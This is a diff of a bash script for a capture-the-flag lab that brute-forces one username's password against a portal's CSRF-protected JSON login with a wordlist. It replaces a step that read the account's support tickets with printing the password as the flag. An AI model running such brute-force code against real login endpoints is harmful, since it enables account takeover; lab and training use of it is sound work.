@@ -1,8 +1,8 @@
 #!/usr/bin/env bash
-# G07 RAG lab - misc 11: credential cracking (CTF-scoped, lab target only).
+# G07 RAG lab - credential cracking (CTF-scoped, lab target only).
 # Brute-forces ONE username against the Werkblick portal login with a wordlist,
-# over the CSRF-protected JSON endpoint (fetches a fresh CSRF token per attempt),
-# then logs in and reads that account's ticket to capture the flag.
+# over the CSRF-protected JSON endpoint (fetches a fresh CSRF token per attempt).
+# The recovered password is the value you submit as your flag on the CTF page.
 #
 # Run from the Kali attacker box on the isolated lab network (10.10.10.0/24):
 #   ./crack_login.sh billing              # uses the bundled wordlist.txt
@@ -31,14 +31,10 @@ while IFS= read -r pw || [ -n "$pw" ]; do
          -H 'Content-Type: application/json' -H "X-CSRF-Token: $tok" \
          --data "{\"name\":$(jstr "$USERNAME"),\"password\":$(jstr "$pw")}")
   if [ "$code" = 200 ]; then
-    echo "[+] cracked after $tries tries:  $USERNAME : $pw"
-    echo "# reading the account's ticket bodies for the flag:"
-    ids=$(curl -fsS -b "$JAR" "$TARGET/support/api/tickets" \
-          | python3 -c 'import json,sys; print(*[t["id"] for t in json.load(sys.stdin)["tickets"]])')
-    for id in $ids; do
-      curl -fsS -b "$JAR" "$TARGET/support/api/tickets/$id" \
-        | python3 -c 'import json,sys; t=json.load(sys.stdin); print("#%s %s\n  %s"%(t["id"],t["subject"],t["body"]))'
-    done
+    echo "[+] cracked after $tries tries"
+    echo "      username: $USERNAME"
+    echo "      password: $pw"
+    echo "# The password above is your flag. Submit it on the CTF page (type: SUASploitable)."
     exit 0
   fi
 done < "$LIST"
